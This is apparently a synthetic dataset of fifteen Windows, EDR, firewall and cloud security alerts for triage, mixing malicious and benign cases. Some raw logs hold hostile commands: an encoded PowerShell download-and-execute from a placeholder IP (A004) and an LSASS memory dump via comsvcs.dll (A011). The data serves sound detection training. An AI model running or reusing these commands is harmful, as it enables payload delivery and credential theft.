@@ -1,0 +1,152 @@
+[
+  {
+    "alert_id": "A001",
+    "timestamp": "2026-12-15T03:12:45Z",
+    "source": "Windows Security",
+    "rule_name": "Multiple failed logons for single account",
+    "host": "WS-FIN-014",
+    "user": "j.miller",
+    "src_ip": "203.0.113.45",
+    "raw_log": "EventID=4625 Count=58 TimeWindow=00:04:10 TargetUserName=j.miller TargetDomainName=CORP LogonType=3 IpAddress=203.0.113.45 IpPort=51544 WorkstationName=- Status=0xC000006D SubStatus=0xC000006A AuthenticationPackage=NTLM"
+  },
+  {
+    "alert_id": "A002",
+    "timestamp": "2026-12-15T05:41:02Z",
+    "source": "Windows Security",
+    "rule_name": "Failed logons for many accounts from single source",
+    "host": "DC-01",
+    "user": "multiple",
+    "src_ip": "198.51.100.17",
+    "raw_log": "EventID=4625 Count=42 DistinctTargetUserNames=41 TimeWindow=00:02:30 SampleUsers=[a.schmidt,b.weber,c.fischer,d.wagner,e.becker] LogonType=3 IpAddress=198.51.100.17 Status=0xC000006D SubStatus=0xC000006A AuthenticationPackage=NTLM"
+  },
+  {
+    "alert_id": "A003",
+    "timestamp": "2026-12-15T22:08:19Z",
+    "source": "Windows Security",
+    "rule_name": "Successful logon after multiple failures",
+    "host": "SRV-APP-02",
+    "user": "a.khan",
+    "src_ip": "198.51.100.23",
+    "raw_log": "EventID=4625 Count=37 TimeWindow=00:06:00 TargetUserName=a.khan IpAddress=198.51.100.23 SubStatus=0xC000006A | followed by EventID=4624 TargetUserName=a.khan LogonType=10 IpAddress=198.51.100.23 WorkstationName=UNKNOWN-PC LogonProcessName=User32 | followed by EventID=4672 SubjectUserName=a.khan PrivilegeList=SeDebugPrivilege,SeBackupPrivilege"
+  },
+  {
+    "alert_id": "A004",
+    "timestamp": "2026-12-16T09:27:51Z",
+    "source": "Sysmon",
+    "rule_name": "Office application spawned encoded PowerShell",
+    "host": "WS-HR-007",
+    "user": "l.meyer",
+    "src_ip": "10.0.12.57",
+    "raw_log": "Sysmon EventID=1 Image=C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe CommandLine=\"powershell.exe -nop -w hidden -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkALgBEAG8AdwBuAGwAbwBhAGQAUwB0AHIAaQBuAGcAKAAnAGgAdAB0AHAAOgAvAC8AMgAwADMALgAwAC4AMQAxADMALgA3ADcALwB1AHAAZABhAHQAZQAuAHAAcwAxACcAKQA=\" ParentImage=C:\\Program Files\\Microsoft Office\\root\\Office16\\WINWORD.EXE ParentCommandLine=\"WINWORD.EXE /n C:\\Users\\l.meyer\\Downloads\\Invoice_Dec2026.docm\" User=CORP\\l.meyer IntegrityLevel=Medium"
+  },
+  {
+    "alert_id": "A005",
+    "timestamp": "2026-12-16T02:14:33Z",
+    "source": "Windows Security",
+    "rule_name": "New account added to Administrators group",
+    "host": "SRV-FILE-01",
+    "user": "svc_backup2",
+    "src_ip": "10.0.4.88",
+    "raw_log": "EventID=4720 SubjectUserName=t.nguyen TargetUserName=svc_backup2 | followed by EventID=4732 SubjectUserName=t.nguyen MemberName=CN=svc_backup2 TargetUserName=Administrators | SourceWorkstation=WS-DEV-022 (10.0.4.88) Note=No change ticket referenced"
+  },
+  {
+    "alert_id": "A006",
+    "timestamp": "2026-12-16T11:05:12Z",
+    "source": "EDR",
+    "rule_name": "Malware detected",
+    "host": "WS-SALES-031",
+    "user": "m.rossi",
+    "src_ip": "10.0.20.31",
+    "raw_log": "Product=Microsoft Defender for Endpoint ThreatName=Trojan:Win32/Emotet.RPX!MTB FilePath=C:\\Users\\m.rossi\\Downloads\\Order_Details.zip->Order_Details.exe SHA256=3f2a9c7e1b4d8a6f0e5c2b9d7a4f1e8c6b3d0a9f7e4c1b8d5a2f9e6c3b0d7a4e Action=Quarantined Status=Remediated ProcessExecuted=No"
+  },
+  {
+    "alert_id": "A007",
+    "timestamp": "2026-12-16T13:46:40Z",
+    "source": "Email Gateway",
+    "rule_name": "User clicked URL in suspected phishing email",
+    "host": "WS-ACC-012",
+    "user": "s.patel",
+    "src_ip": "10.0.15.12",
+    "raw_log": "Sender=it-support@micros0ft-helpdesk.example.net Recipient=s.patel@corp.example.com Subject=\"Action required: your password expires today\" URL=hxxps://login.micros0ft-helpdesk.example.net/owa/auth ClickTime=2026-12-16T13:46:38Z ClickAction=Allowed (URL not yet categorised) SPF=fail DKIM=none"
+  },
+  {
+    "alert_id": "A008",
+    "timestamp": "2026-12-17T01:03:09Z",
+    "source": "Firewall",
+    "rule_name": "Possible port scan",
+    "host": "FW-EDGE-01",
+    "user": "unknown",
+    "src_ip": "203.0.113.99",
+    "raw_log": "src_ip=203.0.113.99 dst_ip=10.0.5.20 protocol=TCP distinct_dst_ports=1024 dst_port_range=1-1024 time_window=40s action=deny packets=1031 sample_ports=[21,22,23,25,80,135,139,443,445,3389]"
+  },
+  {
+    "alert_id": "A009",
+    "timestamp": "2026-12-17T08:22:57Z",
+    "source": "Cloud Identity",
+    "rule_name": "Impossible travel",
+    "host": "cloud",
+    "user": "k.hoffmann",
+    "src_ip": "192.0.2.150",
+    "raw_log": "Signin1 Time=2026-12-17T07:58:12Z User=k.hoffmann@corp.example.com IP=10.0.30.44 Location=Erlangen,DE App=Outlook Result=Success MFA=Satisfied | Signin2 Time=2026-12-17T08:22:51Z User=k.hoffmann@corp.example.com IP=192.0.2.150 Location=Singapore,SG App=Exchange Online Result=Success MFA=Satisfied (token) DeviceId=unknown"
+  },
+  {
+    "alert_id": "A010",
+    "timestamp": "2026-12-17T14:30:00Z",
+    "source": "Sysmon",
+    "rule_name": "Periodic outbound connections to rare destination",
+    "host": "WS-ENG-019",
+    "user": "p.kowalski",
+    "src_ip": "10.0.22.19",
+    "raw_log": "Sysmon EventID=3 Image=C:\\Users\\p.kowalski\\AppData\\Roaming\\svchost.exe DestinationIp=198.51.100.200 DestinationPort=4444 Protocol=tcp Count=120 Interval=60s(+/-2s) TimeWindow=02:00:00 Initiated=true"
+  },
+  {
+    "alert_id": "A011",
+    "timestamp": "2026-12-18T03:51:26Z",
+    "source": "Sysmon",
+    "rule_name": "LSASS memory access",
+    "host": "SRV-APP-02",
+    "user": "a.khan",
+    "src_ip": "10.0.8.12",
+    "raw_log": "Sysmon EventID=10 SourceImage=C:\\Windows\\System32\\rundll32.exe TargetImage=C:\\Windows\\System32\\lsass.exe GrantedAccess=0x1FFFFF | related Sysmon EventID=1 CommandLine=\"rundll32.exe C:\\Windows\\System32\\comsvcs.dll, MiniDump 692 C:\\Windows\\Temp\\ls.dmp full\" User=CORP\\a.khan"
+  },
+  {
+    "alert_id": "A012",
+    "timestamp": "2026-12-18T10:14:08Z",
+    "source": "Windows Security",
+    "rule_name": "Suspicious scheduled task created",
+    "host": "WS-MKT-004",
+    "user": "r.costa",
+    "src_ip": "10.0.18.4",
+    "raw_log": "EventID=4698 SubjectUserName=r.costa TaskName=\\Microsoft\\Windows\\UpdateCheck TaskContent=<Exec><Command>C:\\Users\\Public\\upd.exe</Command></Exec> Trigger=AtLogon RunLevel=HighestAvailable"
+  },
+  {
+    "alert_id": "A013",
+    "timestamp": "2026-12-18T19:00:41Z",
+    "source": "Firewall",
+    "rule_name": "Possible port scan",
+    "host": "FW-CORE-01",
+    "user": "svc_nessus",
+    "src_ip": "10.0.9.15",
+    "raw_log": "src_ip=10.0.9.15 src_host=VS-SCAN-01 dst_net=10.0.20.0/24 protocol=TCP distinct_dst_ports=1000 time_window=15m action=allow scheduled_job=Weekly-Vuln-Scan change_ticket=CHG-1042 (approved, window Thu 19:00-23:00)"
+  },
+  {
+    "alert_id": "A014",
+    "timestamp": "2026-12-19T07:45:13Z",
+    "source": "Windows Security",
+    "rule_name": "Multiple failed logons for single account",
+    "host": "WS-LEG-002",
+    "user": "h.braun",
+    "src_ip": "127.0.0.1",
+    "raw_log": "EventID=4625 Count=3 TimeWindow=00:00:40 TargetUserName=h.braun LogonType=2 WorkstationName=WS-LEG-002 IpAddress=127.0.0.1 SubStatus=0xC000006A | followed by EventID=4624 TargetUserName=h.braun LogonType=2 WorkstationName=WS-LEG-002"
+  },
+  {
+    "alert_id": "A015",
+    "timestamp": "2026-12-19T10:02:55Z",
+    "source": "Windows Security",
+    "rule_name": "User account created",
+    "host": "DC-01",
+    "user": "n.yilmaz",
+    "src_ip": "10.0.2.10",
+    "raw_log": "EventID=4720 SubjectUserName=it.admin.lena TargetUserName=n.yilmaz | followed by EventID=4732 MemberName=CN=n.yilmaz TargetUserName=Remote Desktop Users | Description=\"New starter onboarding, HR ticket HR-2291\" SourceWorkstation=IT-ADM-01 (10.0.2.10)"
+  }
+]
